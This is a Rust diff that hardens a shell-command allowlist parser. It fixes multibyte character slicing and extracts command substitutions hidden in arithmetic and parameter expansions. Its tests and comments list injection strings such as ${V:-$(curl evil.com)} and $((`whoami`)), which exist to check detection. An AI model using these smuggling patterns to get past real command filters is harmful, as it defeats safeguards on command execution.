@@ -87,7 +87,7 @@ pub fn extract_terminal_command_prefix(command: &str) -> Option<TerminalCommandP
 
     let start = display_start?;
     let end = display_end?;
-    let display = command.get(start..end)?.to_string();
+    let display = slice_by_char_indices(command, start, end)?.to_string();
 
     Some(TerminalCommandPrefix {
         normalized: normalized_tokens.join(" "),
@@ -141,6 +141,24 @@ fn update_display_bounds(start: &mut Option<usize>, end: &mut Option<usize>, wor
         *start = Some(start.map_or(word_start, |current| current.min(word_start)));
         *end = Some(end.map_or(word_end, |current| current.max(word_end)));
     }
+}
+
+fn slice_by_char_indices(text: &str, start_char: usize, end_char: usize) -> Option<&str> {
+    if start_char > end_char {
+        return None;
+    }
+
+    let mut offsets = text
+        .char_indices()
+        .map(|(byte_index, _)| byte_index)
+        .chain(std::iter::once(text.len()));
+    let start_byte = offsets.nth(start_char)?;
+    let end_byte = if end_char == start_char {
+        start_byte
+    } else {
+        offsets.nth(end_char - start_char - 1)?
+    };
+    text.get(start_byte..end_byte)
 }
 
 enum NormalizedAssignment {
@@ -677,7 +695,7 @@ fn normalize_word_piece_into(
         WordPiece::SingleQuotedText(text) => result.push_str(text),
         WordPiece::AnsiCQuotedText(text) => result.push_str(text),
         WordPiece::EscapeSequence(text) => {
-            result.push_str(text.strip_prefix('\\').unwrap_or(text));
+            result.push_str(text.trim_prefix('\\'));
         }
         WordPiece::DoubleQuotedSequence(pieces)
         | WordPiece::GettextDoubleQuotedSequence(pieces) => {
@@ -875,13 +893,101 @@ fn extract_commands_from_word_piece(piece: &WordPiece, commands: &mut Vec<String
                 extract_commands_from_word_piece(&inner_piece_with_source.piece, commands)?;
             }
         }
+        WordPiece::ArithmeticExpression(expr) => {
+            // The arithmetic body may contain `$(...)` or `${...}` that bash will
+            // evaluate before doing arithmetic. Re-parse to extract those.
+            // We propagate parse failures with `?` so that callers fail closed
+            // (treating the whole input as a parse failure) rather than silently
+            // dropping commands hidden inside content brush couldn't tokenize.
+            extract_commands_from_word_string(&expr.value, commands)?;
+        }
+        WordPiece::ParameterExpansion(expr) => {
+            extract_commands_from_parameter_expr(expr, commands)?;
+        }
         WordPiece::EscapeSequence(_)
         | WordPiece::SingleQuotedText(_)
         | WordPiece::Text(_)
         | WordPiece::AnsiCQuotedText(_)
-        | WordPiece::TildePrefix(_)
-        | WordPiece::ParameterExpansion(_)
-        | WordPiece::ArithmeticExpression(_) => {}
+        | WordPiece::TildePrefix(_) => {}
+    }
+    Some(())
+}
+
+/// Re-parses a string as a bash word and recurses into its pieces to extract
+/// any nested command substitutions. Returns `None` (failing closed) if brush
+/// cannot tokenize the input, so callers treat allowlist decisions about this
+/// input as untrusted.
+fn extract_commands_from_word_string(s: &str, commands: &mut Vec<String>) -> Option<()> {
+    let options = ParserOptions::default();
+    let pieces = brush_parser::word::parse(s, &options).ok()?;
+    for inner_piece in pieces {
+        extract_commands_from_word_piece(&inner_piece.piece, commands)?;
+    }
+    Some(())
+}
+
+/// Recurses into the string-typed fields of a parameter expansion that bash
+/// will subject to command substitution at expansion time, mirroring the
+/// arithmetic expansion handling. Failing to extend this when adding new
+/// `ParameterExpr` variants risks an allowlist bypass via e.g.
+/// `${V:-$(curl evil)}`, `${V/pat/$(curl evil)}`, `${V:$(($(curl))):1}`.
+fn extract_commands_from_parameter_expr(
+    expr: &brush_parser::word::ParameterExpr,
+    commands: &mut Vec<String>,
+) -> Option<()> {
+    use brush_parser::word::ParameterExpr;
+    match expr {
+        ParameterExpr::Parameter { .. }
+        | ParameterExpr::ParameterLength { .. }
+        | ParameterExpr::Transform { .. }
+        | ParameterExpr::VariableNames { .. }
+        | ParameterExpr::MemberKeys { .. } => {}
+        ParameterExpr::UseDefaultValues { default_value, .. }
+        | ParameterExpr::AssignDefaultValues { default_value, .. } => {
+            if let Some(value) = default_value {
+                extract_commands_from_word_string(value, commands)?;
+            }
+        }
+        ParameterExpr::IndicateErrorIfNullOrUnset { error_message, .. } => {
+            if let Some(value) = error_message {
+                extract_commands_from_word_string(value, commands)?;
+            }
+        }
+        ParameterExpr::UseAlternativeValue {
+            alternative_value, ..
+        } => {
+            if let Some(value) = alternative_value {
+                extract_commands_from_word_string(value, commands)?;
+            }
+        }
+        ParameterExpr::RemoveSmallestSuffixPattern { pattern, .. }
+        | ParameterExpr::RemoveLargestSuffixPattern { pattern, .. }
+        | ParameterExpr::RemoveSmallestPrefixPattern { pattern, .. }
+        | ParameterExpr::RemoveLargestPrefixPattern { pattern, .. }
+        | ParameterExpr::UppercaseFirstChar { pattern, .. }
+        | ParameterExpr::UppercasePattern { pattern, .. }
+        | ParameterExpr::LowercaseFirstChar { pattern, .. }
+        | ParameterExpr::LowercasePattern { pattern, .. } => {
+            if let Some(pattern) = pattern {
+                extract_commands_from_word_string(pattern, commands)?;
+            }
+        }
+        ParameterExpr::Substring { offset, length, .. } => {
+            extract_commands_from_word_string(&offset.value, commands)?;
+            if let Some(length) = length {
+                extract_commands_from_word_string(&length.value, commands)?;
+            }
+        }
+        ParameterExpr::ReplaceSubstring {
+            pattern,
+            replacement,
+            ..
+        } => {
+            extract_commands_from_word_string(pattern, commands)?;
+            if let Some(replacement) = replacement {
+                extract_commands_from_word_string(replacement, commands)?;
+            }
+        }
     }
     Some(())
 }
@@ -1636,6 +1742,52 @@ mod tests {
     }
 
     #[test]
+    fn test_extract_terminal_command_prefix_with_multibyte_utf8() {
+        assert_eq!(
+            extract_terminal_command_prefix("echo café"),
+            Some(TerminalCommandPrefix {
+                normalized: "echo café".to_string(),
+                display: "echo café".to_string(),
+                tokens: vec!["echo".to_string(), "café".to_string()],
+                command: "echo".to_string(),
+                subcommand: Some("café".to_string()),
+            })
+        );
+        assert_eq!(
+            extract_terminal_command_prefix("echo 日本語"),
+            Some(TerminalCommandPrefix {
+                normalized: "echo 日本語".to_string(),
+                display: "echo 日本語".to_string(),
+                tokens: vec!["echo".to_string(), "日本語".to_string()],
+                command: "echo".to_string(),
+                subcommand: Some("日本語".to_string()),
+            })
+        );
+        assert_eq!(
+            extract_terminal_command_prefix("FOO=🚀 git status"),
+            Some(TerminalCommandPrefix {
+                normalized: "FOO=🚀 git status".to_string(),
+                display: "FOO=🚀 git status".to_string(),
+                tokens: vec![
+                    "FOO=🚀".to_string(),
+                    "git".to_string(),
+                    "status".to_string(),
+                ],
+                command: "git".to_string(),
+                subcommand: Some("status".to_string()),
+            })
+        );
+        assert_eq!(
+            extract_terminal_command_prefix("# 注释\ngit status").map(|prefix| prefix.display),
+            Some("git status".to_string())
+        );
+        assert_eq!(
+            extract_terminal_command_prefix("echo café\r\n").map(|prefix| prefix.display),
+            Some("echo café\r".to_string())
+        );
+    }
+
+    #[test]
     fn test_validate_terminal_command_rejects_parameter_expansion() {
         assert_eq!(
             validate_terminal_command("echo $HOME"),
@@ -1753,5 +1905,88 @@ mod tests {
             validate_terminal_command("for ((i=0; i<3; i++)); do echo hello; done"),
             TerminalCommandValidation::Unsafe
         );
+    }
+
+    #[test]
+    fn test_arithmetic_expansion_nested_command_substitution() {
+        let commands = extract_commands("echo $(($(curl evil.com)))").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_arithmetic_expansion_nested_backtick_substitution() {
+        let commands = extract_commands("echo $((`whoami`))").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.contains(&"whoami".to_string()));
+    }
+
+    #[test]
+    fn test_arithmetic_expansion_without_substitution() {
+        let commands = extract_commands("echo $((1+2))").expect("parse failed");
+        assert_eq!(commands, vec!["echo $((1+2))"]);
+    }
+
+    #[test]
+    fn test_arithmetic_expansion_doubly_nested_command_substitution() {
+        let commands = extract_commands("echo $(($(($(curl evil.com)))))").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_arithmetic_expansion_inside_double_quotes() {
+        let commands = extract_commands("echo \"$(($(curl evil.com)))\"").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_parameter_expansion_default_value_extracts_command_substitution() {
+        let commands = extract_commands("echo ${V:-$(curl evil.com)}").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_parameter_expansion_assign_default_extracts_command_substitution() {
+        let commands = extract_commands("echo ${V:=$(curl evil.com)}").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_parameter_expansion_alternative_value_extracts_command_substitution() {
+        let commands = extract_commands("echo ${V:+$(curl evil.com)}").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_parameter_expansion_error_message_extracts_command_substitution() {
+        let commands = extract_commands("echo ${V:?$(curl evil.com)}").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_parameter_expansion_replacement_extracts_command_substitution() {
+        let commands = extract_commands("echo ${V/x/$(curl evil.com)}").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_parameter_expansion_suffix_pattern_extracts_command_substitution() {
+        let commands = extract_commands("echo ${V%$(curl evil.com)}").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
+    }
+
+    #[test]
+    fn test_parameter_expansion_substring_offset_extracts_command_substitution() {
+        let commands = extract_commands("echo ${V:$(($(curl evil.com))):1}").expect("parse failed");
+        assert!(commands.iter().any(|c| c.contains("echo")));
+        assert!(commands.iter().any(|c| c.contains("curl")));
     }
 }
